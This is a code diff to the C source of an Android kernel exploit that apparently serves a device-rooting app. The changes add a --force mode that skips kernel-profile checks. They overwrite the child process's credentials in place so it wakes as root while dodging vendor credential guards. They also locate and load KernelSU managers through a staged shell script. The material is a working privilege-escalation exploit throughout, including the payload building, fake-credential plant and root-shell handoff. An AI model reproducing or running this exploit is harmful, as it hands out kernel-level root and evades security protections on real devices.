@@ -16,9 +16,11 @@
  * Two endgames:
  *
  *   default / shell / verify
- *     One zero write to the child's real cred clears uid/gid.  The child
- *     calls setuid(0) and execs sh -> uid 0 in u:r:shell:s0.  This is a
- *     shell-domain root with only the bounding-set capabilities.
+ *     Two in-place zero writes to the child's real cred: uid/gid, then
+ *     euid/egid.  The child wakes already root, skips setuid(0) (vendor
+ *     credential guards kill that transition), and execs sh -> uid 0 in
+ *     u:r:shell:s0 with the full capability set that execve gives euid 0.
+ *     The saved uid stays 2000, so resuid reads 0/0/2000.
  *
  *   fake
  *     Point task->cred at a fake full-capability cred in the reclaimed
@@ -28,8 +30,9 @@
  *     It forks instead; copy_creds() hands the worker a private cred with
  *     cred == real_cred and a real SELinux blob, so the worker can safely
  *     normalize uid/gid.  The worker then execs ksud late-load, which
- *     finds the installed KernelSU, KernelSU-Next or SukiSU Ultra
- *     libksud.so -- including repackaged managers with randomized
+ *     finds the installed KernelSU, KernelSU-Next, SukiSU Ultra or
+ *     ReSukiSU (now BakaSU) libksud.so -- including repackaged
+ *     managers with randomized
  *     package names or renamed libraries -- and loads that manager's
  *     android14-6.1 module.
  *     In Samsung mode (--samsung) there is no discovery: the bundled
@@ -41,7 +44,9 @@
  * The trigger leaves a stale timerqueue node; every failed plant parks
  * without reaping (a reaped uncontrolled node panics this kernel).  Reboot
  * is the only cleanup.  Event ids and the linear-map base are discovered at
- * runtime; the tracefs metadata files are not readable from the shell domain.
+ * runtime; the tracefs metadata files are root-only on most builds, so the
+ * ids are learned from a capture and only cross-checked when the id file can
+ * be read.
  */
 #define _GNU_SOURCE
 #include <stdio.h>
@@ -102,6 +107,13 @@
  * without it is a generic build and would treat --samsung as a mode name.
  */
 #define TIMER_SAMSUNG_MARKER "TIMER_SAMSUNG=1"
+/*
+ * Feature marker for --force.  Same idea as the Samsung marker: an app that
+ * offers the switch scans for this literal and only passes the flag to a
+ * binary that carries it, so an older binary is never handed an argument it
+ * would have to parse as a mode name.
+ */
+#define TIMER_FORCE_MARKER "TIMER_FORCE=1"
 /*
  * Samsung mode is pinned to the diabl0w/KernelSU build.  It shares the
  * upstream KernelSU package name (its release is identified by a
@@ -450,6 +462,14 @@ static int release_prefix_matches(const char *prefix, const char *running)
     return running[lp] == '\0' || running[lp] == '-';
 }
 
+/*
+ * --force is set from argv but read by load_conf(), which runs before main's
+ * argument loop reaches the flag, so the state has to be declared above it.
+ * logf() is likewise forward-declared here for the same reason.
+ */
+static int g_force;
+static void logf(const char *fmt, ...);
+
 static int load_conf(const char *path)
 {
     FILE *f;
@@ -469,6 +489,12 @@ static int load_conf(const char *path)
 
     if (g_conf_overflow)
         return -1;
+    /*
+     * Required fields are never relaxed, with or without --force.  A zeroed
+     * offset does not produce a failed plant, it writes the endgame over
+     * whatever happens to sit at that address, so a conf missing one is a
+     * broken conf rather than a mismatched one.
+     */
     if (!g_cfg.static_timer_site || !g_cfg.selinux_state_static ||
         !g_cfg.task_cred_off || !g_cfg.copy_process_low21 ||
         !g_cfg.task_alloc_bytes || !g_cfg.ksu_kmi[0] || !g_cfg.cred_req ||
@@ -487,40 +513,78 @@ static int load_conf(const char *path)
         g_cfg.cred_size = g_cfg.cred_req;
     g_cfg.timer_site_low21 = g_cfg.static_timer_site & 0x1fffffULL;
 
+    /*
+     * Identity mismatches below are what --force relaxes: they say "this
+     * profile belongs to another kernel", which is exactly the case it exists
+     * for.  Each one is logged with both values so the resulting run can be
+     * read as "ran anyway, here is how far off it was".
+     */
     if (g_cfg.release[0] && !release_matches(g_cfg.release, g_kernel))
     {
-        fprintf(stderr, "[-] conf release mismatch: conf=%s running=%s\n",
-                g_cfg.release, g_kernel);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr, "[-] conf release mismatch: conf=%s running=%s\n",
+                    g_cfg.release, g_kernel);
+            return -1;
+        }
+        logf("[force] conf release mismatch: conf=%s running=%s"
+             " - running anyway\n", g_cfg.release, g_kernel);
     }
     if (g_cfg.release_prefix[0] &&
         !release_prefix_matches(g_cfg.release_prefix, g_kernel))
     {
-        fprintf(stderr, "[-] conf release prefix mismatch: conf=%s running=%s\n",
-                g_cfg.release_prefix, g_kernel);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr, "[-] conf release prefix mismatch: conf=%s"
+                    " running=%s\n", g_cfg.release_prefix, g_kernel);
+            return -1;
+        }
+        logf("[force] conf release prefix mismatch: conf=%s running=%s"
+             " - running anyway\n", g_cfg.release_prefix, g_kernel);
     }
     if (g_cfg.samsung_mode && !g_cfg.defex_creds_hash)
     {
-        fprintf(stderr,
-                "[-] samsung profile missing defex_creds_hash: %s\n", path);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] samsung profile missing defex_creds_hash: %s\n", path);
+            return -1;
+        }
+        logf("[force] samsung profile missing defex_creds_hash - the DEFEX"
+             " clear will write to offset 0 and is likely to fail\n");
     }
     if (g_cfg.samsung_mode &&
         strcmp(g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE) != 0)
     {
-        fprintf(stderr,
-                "[-] samsung profile targets %s; Samsung mode requires"
-                " the diabl0w/KernelSU build (%s)\n",
-                g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] samsung profile targets %s; Samsung mode requires"
+                    " the diabl0w/KernelSU build (%s)\n",
+                    g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
+            return -1;
+        }
+        logf("[force] samsung profile targets %s, not %s - running anyway\n",
+             g_cfg.samsung_package, SAMSUNG_MANAGER_PACKAGE);
     }
     if (g_cfg.page_size != (unsigned long)sysconf(_SC_PAGESIZE))
     {
-        fprintf(stderr,
-                "[-] conf page size mismatch: conf=%lu running=%ld\n",
-                g_cfg.page_size, sysconf(_SC_PAGESIZE));
-        return -1;
+        if (!g_force)
+        {
+            fprintf(stderr,
+                    "[-] conf page size mismatch: conf=%lu running=%ld\n",
+                    g_cfg.page_size, sysconf(_SC_PAGESIZE));
+            return -1;
+        }
+        /*
+         * PAGE is a compile-time-shaped macro over g_tgt->page_size and feeds
+         * SLAB_MASK and every offset derived from it, so this one is not a
+         * cosmetic difference: the plant will look for a slab at a period the
+         * kernel does not use.  It is still the user's call under --force.
+         */
+        logf("[force] conf page size mismatch: conf=%lu running=%ld - every"
+             " slab offset is derived from it, expect the plant to miss\n",
+             g_cfg.page_size, sysconf(_SC_PAGESIZE));
     }
     if (!g_cfg.page_size || !g_cfg.slab_size ||
         (g_cfg.page_size & (g_cfg.page_size - 1)) ||
@@ -528,6 +592,34 @@ static int load_conf(const char *path)
     {
         fprintf(stderr, "[-] conf page/slab size is not a power of two\n");
         return -1;
+    }
+
+    /*
+     * Structural sanity that keeps a coherent plant possible at all.  These
+     * are fatal under --force too: a slab that is not page_size << slab_order
+     * or a timer_site that cannot be expressed in the 21 bits the filter
+     * compares cannot be "tried anyway" - the run would either never match
+     * its own anchor or write outside the object it just freed.
+     */
+    if (g_force)
+    {
+        if (g_cfg.slab_size != ((unsigned long)g_cfg.page_size <<
+                                g_cfg.slab_order))
+        {
+            fprintf(stderr, "[-] --force: slab_size %#lx != page_size %#lx <<"
+                    " slab_order %u; this profile cannot describe a slab,"
+                    " refusing\n", g_cfg.slab_size,
+                    (unsigned long)g_cfg.page_size, g_cfg.slab_order);
+            return -1;
+        }
+        if (g_cfg.timer_site_low21 !=
+            (g_cfg.static_timer_site & 0x1fffffULL))
+        {
+            fprintf(stderr, "[-] --force: timer_site %#llx is inconsistent"
+                    " with itself, refusing\n",
+                    (unsigned long long)g_cfg.static_timer_site);
+            return -1;
+        }
     }
 
     base = strrchr(path, '/');
@@ -572,6 +664,17 @@ static int selfcheck_profile(void)
           (unsigned long long)COPY_PROCESS_LOW21);
     CHECK(CRED_UID_OFF == 4 || CRED_UID_OFF == 8,
           "cred_uid_off %#llx is the cred.usage width (4 or 8)",
+          (unsigned long long)CRED_UID_OFF);
+    /*
+     * The endgame zeroes uid/gid and then euid/egid with two 8-byte writes.
+     * struct cred always has uid, gid, suid, sgid between them, so the
+     * effective word is the real one plus 0x10 on both the 6.1 (usage 4)
+     * and the 6.6 (usage 8) layout.  If a future layout breaks that, the
+     * euid write lands on suid/sgid and the child wakes with euid 2000.
+     */
+    CHECK(CRED_EUID_OFF == CRED_UID_OFF + 0x10,
+          "cred_euid_off %#llx == cred_uid_off %#llx + 0x10",
+          (unsigned long long)CRED_EUID_OFF,
           (unsigned long long)CRED_UID_OFF);
     CHECK(FAKE_CRED_OFF == 0x18,
           "fake_cred_off %#llx == 0x18", (unsigned long long)FAKE_CRED_OFF);
@@ -638,6 +741,8 @@ struct child_report
     int uid, euid;
     int setuid_ret, setuid_errno;
     int ruid, reuid, rsuid;
+    /* 1 when the plant already set euid, so no setuid(0) was issued. */
+    int skipped;
 };
 
 static _Atomic int g_go, g_stop, g_locker_started, g_locker_cpu;static _Atomic int g_exec_tid, g_target_tgid;
@@ -898,12 +1003,13 @@ static void logf(const char *fmt, ...)
     }
 }
 
-/* Real uid as seen through /proc.  The zero plant writes cred->uid; reading
- * it back is the only way to know the stale rb_erase actually ran on the
+/* One Uid:/Gid: field as seen through /proc (0=real, 1=effective,
+ * 2=saved, 3=fs).  The zero plant writes the cred word in place; reading it
+ * back is the only way to know the stale rb_erase actually ran on the
  * payload, because a later reclaim of the same page can make run_plant()
  * report success even when the write happened before the payload was in
  * place. */
-static int proc_uid(pid_t pid)
+static int proc_id(pid_t pid, const char *key, int idx)
 {
     char path[64], buf[512];
     int fd, n;
@@ -918,13 +1024,20 @@ static int proc_uid(pid_t pid)
     if (n <= 0)
         return -1;
     buf[n] = 0;
-    p = strstr(buf, "\nUid:");
+    p = strstr(buf, key);
     if (!p)
         return -1;
-    p += 5;
-    while (*p == ' ' || *p == '\t')
-        p++;
-    return atoi(p);
+    p += strlen(key);
+    for (int i = 0; i <= idx; i++)
+    {
+        while (*p == ' ' || *p == '\t')
+            p++;
+        if (i == idx)
+            return atoi(p);
+        while (*p >= '0' && *p <= '9')
+            p++;
+    }
+    return -1;
 }
 
 static int wr(const char *p, const char *s)
@@ -1009,6 +1122,29 @@ static int rd_file(const char *path, char *buf, size_t cap)
 }
 
 /*
+ * One event's per-boot id, as the kernel writes it into a record's
+ * common_type.  The file is authoritative when it can be read, but tracefs
+ * creates it 0440 root:root; a vendor build that opens tracefs to shell for
+ * `enable`/`trace` does not necessarily open this too.  Failure is therefore
+ * normal and the caller falls back to reading the ids out of a capture.
+ */
+static int event_id(const char *name, unsigned *out)
+{
+    char path[192], val[32], *end;
+    long v;
+
+    snprintf(path, sizeof(path), TR "/events/kmem/%s/id", name);
+    if (rd_file(path, val, sizeof(val)) <= 0)
+        return -1;
+    errno = 0;
+    v = strtol(val, &end, 10);
+    if (errno || end == val || v <= 0 || v > 0xffff)
+        return -1;
+    *out = (unsigned)v;
+    return 0;
+}
+
+/*
  * Enable the three kmem events the exploit reads.
  *
  * The rss_stat trigger is the documented single-write path, but a failed
@@ -1029,14 +1165,26 @@ static void enable_events(void)
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
     {
         char path[192], cmd[128], val[16];
+        int seen;
 
         snprintf(cmd, sizeof(cmd), "enable_event:kmem:%s\n", evs[i]);
         wr(TR "/events/kmem/rss_stat/trigger", cmd);
         snprintf(path, sizeof(path), TR "/events/kmem/%s/enable", evs[i]);
-        if (rd_file(path, val, sizeof(val)) > 0 && val[0] == '1')
+        seen = rd_file(path, val, sizeof(val));
+        if (seen > 0 && val[0] == '1')
             continue;
         wr(path, "1");
-        if (rd_file(path, val, sizeof(val)) <= 0 || val[0] != '1')
+        seen = rd_file(path, val, sizeof(val));
+        /*
+         * Only a readable "not 1" proves the event is off.  tracefs creates
+         * `enable` 0440 root on vendor builds and the exploit runs as the
+         * shell uid, so a denied read is the normal case, not a disabled
+         * event: warn only when the value could be read and is wrong.  The
+         * false warning here used to be reported as `trace_event_disabled`
+         * even though the rss_stat trigger had enabled the events and the
+         * capture worked.
+         */
+        if (seen > 0 && val[0] != '1')
             logf("[!] kmem:%s is not enabled (%s); captures that need it "
                  "will read nothing\n", evs[i], path);
     }
@@ -1331,12 +1479,16 @@ static int scan_task_allocs(const unsigned char *b, size_t n, int pid,
 struct page_pair
 {
     unsigned long long pfn;
-    unsigned alloc_type, free_type, hits;
+    unsigned alloc_type, free_type;
 };
 
 /*
- * Page event ids are assigned at boot and the tracefs metadata is root-only.
- * Allocate/free anonymous pages and pair the same pfn: first alloc, then free.
+ * Page event ids are assigned at boot.  events/kmem/<event>/id states them
+ * outright but is 0440 root:root, so on most builds it cannot be read from
+ * the shell domain; read it when possible and otherwise learn both ids from
+ * a capture.  The capture allocates anonymous pages and frees them again, so
+ * nearly every pfn is seen as alloc-then-free; the id pair that the majority
+ * of pfns agree on is the answer.
  */
 static int discover_page_types(unsigned char *raw)
 {
@@ -1390,7 +1542,6 @@ static int discover_page_types(unsigned char *raw)
                     pairs[k].alloc_type = type;
                 else if (!pairs[k].free_type)
                     pairs[k].free_type = type;
-                pairs[k].hits++;
                 goto next;
             }
         }
@@ -1404,31 +1555,89 @@ static int discover_page_types(unsigned char *raw)
              * and the garbage is reported as page_free -- which leaves
              * scan_reclaim() watching an event that never fires. */
             pairs[np].free_type = 0;
-            pairs[np].hits = 1;
             np++;
         }
     next:;
     }
 
     {
-        struct page_pair *best = NULL;
+        /*
+         * Vote for the (alloc, free) id pair by how many pfns agree, not by
+         * how many records one pfn has.
+         *
+         * The old code took the pair of the single pfn with the most
+         * records.  A pfn can legitimately have three: direct reclaim run in
+         * this task's context during a page fault frees a page cache page
+         * (common_pid is the faulting task), the next fault is handed that
+         * same pfn, and munmap frees it again -- free, alloc, free.  That
+         * pair inverts the two ids, outvotes the ~1024 ordinary two-record
+         * pfns, and leaves `g_t_page_alloc` pointing at mm_page_free.  The
+         * calibration burst is all allocations, so vote_base() then finds
+         * zero page records and prints `best=0 count=0` with a perfectly
+         * good slab geometry and timer_site.  One pfn must not outvote a
+         * thousand: count agreeing pfns instead.
+         */
+        struct id_vote
+        {
+            unsigned a, f;
+            int n;
+        } vote[32];
+        int nv = 0, best = -1;
+        unsigned file_a = 0, file_f = 0;
+        int have_file;
 
         for (int k = 0; k < np; k++)
-            if (pairs[k].alloc_type && pairs[k].free_type &&
-                pairs[k].alloc_type != pairs[k].free_type &&
-                (!best || pairs[k].hits > best->hits))
-                best = &pairs[k];
-        if (!best)
+        {
+            int j;
+
+            if (!pairs[k].alloc_type || !pairs[k].free_type ||
+                pairs[k].alloc_type == pairs[k].free_type)
+                continue;
+            for (j = 0; j < nv; j++)
+                if (vote[j].a == pairs[k].alloc_type &&
+                    vote[j].f == pairs[k].free_type)
+                {
+                    vote[j].n++;
+                    break;
+                }
+            if (j == nv && nv < (int)(sizeof(vote) / sizeof(vote[0])))
+            {
+                vote[nv].a = pairs[k].alloc_type;
+                vote[nv].f = pairs[k].free_type;
+                vote[nv].n = 1;
+                nv++;
+            }
+        }
+        for (int j = 0; j < nv; j++)
+            if (best < 0 || vote[j].n > vote[best].n)
+                best = j;
+
+        have_file = !event_id("mm_page_alloc", &file_a) &&
+                    !event_id("mm_page_free", &file_f) && file_a != file_f;
+        if (best < 0 && !have_file)
         {
             logf("[-] page event ids not found (records=%zu pairs=%d)\n",
                  (size_t)n, np);
             return -1;
         }
-        g_t_page_alloc = best->alloc_type;
-        g_t_page_free = best->free_type;
+        if (best >= 0)
+        {
+            g_t_page_alloc = vote[best].a;
+            g_t_page_free = vote[best].f;
+        }
+        if (have_file)
+        {
+            if (best >= 0 && (file_a != g_t_page_alloc ||
+                              file_f != g_t_page_free))
+                logf("[!] page event ids: capture voted alloc=%u free=%u, "
+                     "tracefs says alloc=%u free=%u; using tracefs\n",
+                     g_t_page_alloc, g_t_page_free, file_a, file_f);
+            g_t_page_alloc = file_a;
+            g_t_page_free = file_f;
+        }
+        logf("[ids] page_alloc=%u page_free=%u pairs=%d\n", g_t_page_alloc,
+             g_t_page_free, np);
     }
-    logf("[ids] page_alloc=%u page_free=%u pairs=%d\n",
-         g_t_page_alloc, g_t_page_free, np);
     return 0;
 }
 
@@ -2077,6 +2286,38 @@ static void build_payload(unsigned char *buf, size_t off,
 }
 
 /*
+ * Android's global runtime variables. init exports them at boot
+ * (init.environ.rc, derive_classpath), and ART needs them: without
+ * BOOTCLASSPATH, app_process exits without output. The root child is
+ * exec'd with a minimal envp, so the stage script would hand ksud late-load,
+ * and through it every module script and daemon, an environment without
+ * them. This process was started from Shizuku or adb and still has them:
+ * write them into the script.
+ */
+static void write_runtime_env(int fd)
+{
+    static const char *const keys[] = {
+        "BOOTCLASSPATH", "DEX2OATBOOTCLASSPATH", "SYSTEMSERVERCLASSPATH",
+        "STANDALONE_SYSTEMSERVER_JARS", "ANDROID_RUNTIME_ROOT",
+        "ANDROID_ART_ROOT", "ANDROID_I18N_ROOT", "ANDROID_TZDATA_ROOT",
+        "ANDROID_ASSETS", "ANDROID_STORAGE", "EXTERNAL_STORAGE",
+        "ASEC_MOUNTPOINT", NULL};
+
+    for (const char *const *k = keys; *k; k++)
+    {
+        const char *v = getenv(*k);
+
+        if (!v || !*v || strpbrk(v, "'\n\r"))
+            continue;
+        (void)!write(fd, "export ", 7);
+        (void)!write(fd, *k, strlen(*k));
+        (void)!write(fd, "='", 2);
+        (void)!write(fd, v, strlen(v));
+        (void)!write(fd, "'\n", 2);
+    }
+}
+
+/*
  * Samsung endgame, ported from SamTimer / BuSung-dev Root-My-Galaxy:
  *
  *   - the worker is already in u:r:init:s0 and has bind-mounted the bundled
@@ -2156,9 +2397,80 @@ static void write_ksu_script_samsung(void)
     (void)!write(fd, "'\nKMI=", 6);
     (void)!write(fd, g_cfg.ksu_kmi, strlen(g_cfg.ksu_kmi));
     (void)!write(fd, "\n", 1);
+    write_runtime_env(fd);
     (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
     (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
+}
+
+/*
+ * Manager packages the generic late-load stage prefers, in priority order.
+ * Keep in sync with the PKGS assignment in write_ksu_script().
+ */
+static const char *const KSU_MANAGER_PACKAGES[] = {
+    "me.weishu.kernelsu",
+    "com.rifsxd.ksunext",
+    "com.sukisu.ultra",
+    "com.resukisu.resukisu", /* ReSukiSU, renamed to BakaSU */
+    NULL
+};
+
+/*
+ * Resolve the first installed manager's ksud while the process is still the
+ * launching shell user.  The fake-cred worker wakes with a negative real uid
+ * (the high half of a kernel pointer), so pm cannot run there and /data/app
+ * cannot be listed; baking the answer into the stage script is what lets a
+ * manager be found at all.
+ *
+ * Returns 1 and fills the buffers on success.
+ */
+static int resolve_ksu_manager(char *pkg, size_t pkg_len,
+                               char *ksud, size_t ksud_len,
+                               char *apk, size_t apk_len)
+{
+    char cmd[192];
+    char line[512];
+
+    for (int i = 0; KSU_MANAGER_PACKAGES[i]; i++)
+    {
+        snprintf(cmd, sizeof(cmd),
+                 "/system/bin/cmd package path %s 2>/dev/null",
+                 KSU_MANAGER_PACKAGES[i]);
+        FILE *fp = popen(cmd, "r");
+        if (!fp)
+            continue;
+        line[0] = '\0';
+        (void)!fgets(line, sizeof(line), fp);
+        pclose(fp);
+        char *nl = strchr(line, '\n');
+        if (nl)
+            *nl = '\0';
+        char *path = strchr(line, ':');
+        path = path ? path + 1 : line;
+        if (!*path)
+            continue;
+
+        char dir[512];
+        snprintf(dir, sizeof(dir), "%s", path);
+        char *slash = strrchr(dir, '/');
+        if (!slash)
+            continue;
+        *slash = '\0';
+
+        char lib[512];
+        snprintf(lib, sizeof(lib), "%s/lib/arm64/libksud.so", dir);
+        if (access(lib, X_OK) != 0)
+        {
+            snprintf(lib, sizeof(lib), "%s/lib/arm64-v8a/libksud.so", dir);
+            if (access(lib, X_OK) != 0)
+                continue;
+        }
+        snprintf(pkg, pkg_len, "%s", KSU_MANAGER_PACKAGES[i]);
+        snprintf(ksud, ksud_len, "%s", lib);
+        snprintf(apk, apk_len, "%s", path);
+        return 1;
+    }
+    return 0;
 }
 
 /* GhostLock's final stage, reduced to its root-child handoff. */
@@ -2174,12 +2486,14 @@ static void write_ksu_script(void)
         "#!/system/bin/sh\n"
         "echo \"[ksu] start uid=$(id -u) selinux=$(getenforce)\"\n"
         "grep -E '^(Cap|Seccomp)' /proc/self/status\n"
-        /* Try upstream KernelSU, KernelSU-Next and SukiSU Ultra first. */
-        "PKGS='me.weishu.kernelsu com.rifsxd.ksunext com.sukisu.ultra'\n";
+        /* Try upstream KernelSU, KernelSU-Next, SukiSU Ultra and
+         * ReSukiSU/BakaSU first.  BakaSU kept the ReSukiSU package name. */
+        "PKGS='me.weishu.kernelsu com.rifsxd.ksunext com.sukisu.ultra "
+        "com.resukisu.resukisu'\n";
     static const char script_tail[] =
-        "KSUD=''\n"
-        "PKG=''\n"
-        "APK=''\n"
+        "KSUD=${KSUD:-}\n"
+        "PKG=${PKG:-}\n"
+        "APK=${APK:-}\n"
         "lib_for() {\n"
         "  d=$(dirname \"$1\")\n"
         "  for c in \"$d/lib/arm64/libksud.so\" "
@@ -2345,6 +2659,20 @@ static void write_ksu_script(void)
     (void)!write(fd, "KMI=", 4);
     (void)!write(fd, g_cfg.ksu_kmi, strlen(g_cfg.ksu_kmi));
     (void)!write(fd, "\n", 1);
+    {
+        char mgr_pkg[96], mgr_ksud[512], mgr_apk[512];
+        if (resolve_ksu_manager(mgr_pkg, sizeof(mgr_pkg),
+                                mgr_ksud, sizeof(mgr_ksud),
+                                mgr_apk, sizeof(mgr_apk)))
+        {
+            char hint[1200];
+            snprintf(hint, sizeof(hint),
+                     "KSUD='%s'\nPKG='%s'\nAPK='%s'\n",
+                     mgr_ksud, mgr_pkg, mgr_apk);
+            (void)!write(fd, hint, strlen(hint));
+        }
+    }
+    write_runtime_env(fd);
     (void)!write(fd, script_tail, sizeof(script_tail) - 1);
     close(fd);
     (void)chmod("/data/local/tmp/ksu_stage.sh", 0755);
@@ -3527,29 +3855,44 @@ static int wait_child_main(const char *mode, int samsung)
         {
             char *const av[] = {(char *)"sh",
                                 (char *)"/data/local/tmp/ksu_stage.sh", NULL};
-            long sg, su;
+            long sg = 0, su = 0;
             uid_t ru = 0, eu = 0, suid = 0;
-            int se;
+            int se = 0;
 
-            errno = 0;
-            sg = syscall(SYS_setresgid, 0, 0, 0);
-            se = errno;
-            logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
-            errno = 0;
-            su = syscall(SYS_setuid, 0);
-            se = errno;
+            /*
+             * The fake cred already carries uid=euid=0 and the full
+             * capability set, so the worker is root on its first
+             * instruction.  Issuing setresgid/setuid here would only ask a
+             * vendor credential guard to look at a task whose uid was
+             * planted, which is what we are avoiding (see the zero path).
+             */
+            if (rep.euid != 0)
+            {
+                errno = 0;
+                sg = syscall(SYS_setresgid, 0, 0, 0);
+                se = errno;
+                logf("[fake] worker setresgid(0)=%ld errno=%d\n", sg, se);
+                errno = 0;
+                su = syscall(SYS_setuid, 0);
+                se = errno;
+            }
+            else
+            {
+                logf("[fake] worker already uid=0 euid=0; no setuid\n");
+            }
             getresuid(&ru, &eu, &suid);
             rep.setuid_ret = (int)su;
             rep.setuid_errno = se;
             rep.ruid = (int)ru;
             rep.reuid = (int)eu;
             rep.rsuid = (int)suid;
+            rep.skipped = rep.euid == 0;
             (void)write(4, &rep, sizeof(rep));
             close(4);
-            logf("[fake] worker setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
+            logf("[fake] worker setuid(0)=%d errno=%d resuid=%d/%d/%d%s\n",
                  rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid,
-                 rep.rsuid);
-            if (su != 0)
+                 rep.rsuid, rep.skipped ? " (planted)" : "");
+            if (su != 0 || rep.reuid != 0)
                 _exit(4);
             if (samsung)
             {
@@ -3587,21 +3930,38 @@ static int wait_child_main(const char *mode, int samsung)
     }
 
     /*
-     * Normalize gid before uid and before the fake/KSU branch, so the
-     * worker always starts with uid and gid 0.  Plant 1 of mode 0 leaves
-     * egid 2000; the fake cred instead carries the full capability set.
-     * A gid change to 0 from a non-zero gid would otherwise drop the
-     * capability sets across execve() via cap_bprm's setgid downgrade.
+     * The zero plant writes uid/gid and then euid/egid in place, so the
+     * child wakes with the state setuid(0) would have produced: uid 0,
+     * euid 0, saved uid still 2000.  It execs directly.  No credential
+     * syscall is issued on purpose: vendor root guards (BBK secureguard and
+     * relatives) hook setuid/sys_exit and kill the task when a non-root
+     * caller raises its effective uid, and the kill is silent (the parent
+     * sees exit status 0, no report).  The planted euid also gives execve
+     * the full capability set through handle_privileged_root().
+     *
+     * The fallback is only for a build whose euid write did not land; the
+     * parent retries it, so euid is normally already 0 here.
      */
-    errno = 0;
+    if (rep.euid != 0)
     {
-        long sg = syscall(SYS_setresgid, 0, 0, 0);
+        errno = 0;
+        {
+            long sg = syscall(SYS_setresgid, 0, 0, 0);
 
-        logf("[child] setresgid(0)=%ld errno=%d\n", sg, errno);
+            logf("[child] setresgid(0)=%ld errno=%d\n", sg, errno);
+        }
+        errno = 0;
+        rep.setuid_ret = (int)syscall(SYS_setuid, 0);
+        rep.setuid_errno = errno;
+        logf("[!] euid plant missed; fell back to setuid(0)\n");
     }
-    errno = 0;
-    rep.setuid_ret = (int)syscall(SYS_setuid, 0);
-    rep.setuid_errno = errno;
+    else
+    {
+        rep.setuid_ret = 0;
+        rep.setuid_errno = 0;
+        rep.skipped = 1;
+        logf("[child] already uid=0 euid=0; no setuid(0)\n");
+    }
     {
         uid_t ru = 0, eu = 0, su = 0;
 
@@ -3612,11 +3972,12 @@ static int wait_child_main(const char *mode, int samsung)
     }
     (void)write(4, &rep, sizeof(rep));
     close(4);
-    logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d\n",
-         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid);
-    if (rep.setuid_ret != 0 || rep.reuid != 0)
+    logf("[child] setuid(0)=%d errno=%d resuid=%d/%d/%d%s\n",
+         rep.setuid_ret, rep.setuid_errno, rep.ruid, rep.reuid, rep.rsuid,
+         rep.skipped ? " (planted)" : "");
+    if (rep.reuid != 0)
     {
-        logf("[-] setuid(0) failed; not running a shell\n");
+        logf("[-] not euid 0; not running a shell\n");
         _exit(4);
     }
 
@@ -3665,7 +4026,7 @@ static void detect_device(void)
 static void print_usage(const char *argv0)
 {
     fprintf(stderr,
-            "usage: %s --conf <conf> [--protocol N] [--samsung]"
+            "usage: %s --conf <conf> [--protocol N] [--samsung] [--force]"
             " [ids|leak|shell|fake|permissive] [target|selfcheck|probe|cpu N]\n",
             argv0 ? argv0 : "timer");
 }
@@ -3675,13 +4036,13 @@ static void print_usage(const char *argv0)
  * timer without being updated itself.  Older apps start the binary without
  * --conf (and without --protocol), which would otherwise make it run a plant
  * with the wrong/absent kernel profile.  Refuse loudly instead so the log the
- * old app displays tells the user to update TimerRoot.
+ * old app displays tells the user to update Chillet's Laboratory.
  */
 static void old_app_notice(int app_protocol)
 {
     logf("\n");
     logf("============================================================\n");
-    logf("[!] BREAKING CHANGE: TimerRoot app is too old\n");
+    logf("[!] BREAKING CHANGE: Chillet's Laboratory app is too old\n");
     logf("[!] OLD_APP_DETECTED app_protocol=%d required=%d\n",
          app_protocol, APP_PROTOCOL);
     /*
@@ -3694,7 +4055,7 @@ static void old_app_notice(int app_protocol)
     logf("must be started with --conf and --protocol. The app that started\n");
     logf("it did not, so it predates the conf-driven update.\n");
     logf("\n");
-    logf("Update TimerRoot to the latest version, then install the exploit\n");
+    logf("Update Chillet's Laboratory to the latest version, then install the exploit\n");
     logf("again with \"Download exploit\" (or Prepare).\n");
     logf("Refusing to run without a profile: doing so could panic the kernel.\n");
     logf("============================================================\n");
@@ -3764,6 +4125,11 @@ int main(int argc, char **argv)
             g_samsung_stage = 1;
             argi++;
         }
+        else if (!strcmp(argv[argi], "--force"))
+        {
+            g_force = 1;
+            argi++;
+        }
         else
         {
             break;
@@ -3822,6 +4188,13 @@ int main(int argc, char **argv)
     }
     logf("[+] device=%s kernel=%s pagesize=%ld profile=%s conf=%s\n",
          g_device, g_kernel, sysconf(_SC_PAGESIZE), g_tgt->name, conf_path);
+    if (g_force)
+    {
+        logf("[!] FORCE MODE: profile gates are logged, not enforced.\n");
+        logf("[!] This profile was not derived for this kernel.  A run that"
+             " does not match will most likely hang the plant or fail at the"
+             " slab stage; stop here if you wanted a real result.\n");
+    }
     if (g_samsung_stage)
         logf("[+] samsung endgame enabled (package=%s defex=%#llx)\n",
              g_cfg.samsung_package, DEFEX_CREDS_HASH_STATIC);
@@ -3834,11 +4207,11 @@ int main(int argc, char **argv)
     {
         printf("target=lynx\ndevice=%s\nkernel=%s\npagesize=%lu\n"
                "profile=%s\nconf=%s\ntimer_site=%#llx\nprotocol=%d\n"
-               "samsung=%d\n%s\n%s\n",
+               "samsung=%d\n%s\n%s\n%s\n",
                g_device, g_kernel, (unsigned long)PAGE, g_tgt->name,
                conf_path, (unsigned long long)STATIC_TIMER_SITE,
                APP_PROTOCOL, g_cfg.samsung_mode, TIMER_PROTOCOL_MARKER,
-               TIMER_SAMSUNG_MARKER);
+               TIMER_SAMSUNG_MARKER, TIMER_FORCE_MARKER);
         return 0;
     }
 
@@ -3944,40 +4317,67 @@ int main(int argc, char **argv)
 
     if (!g_fake_stage)
     {
-        struct plant_res r;
-        int landed = 0;
-
-        for (int a = 0; a < 6 && !landed; a++)
+        /*
+         * Two zero words, both written into the child's live cred while it
+         * is blocked on the go pipe:
+         *
+         *   cred+uid_off  -> uid, gid
+         *   cred+euid_off -> euid, egid
+         *
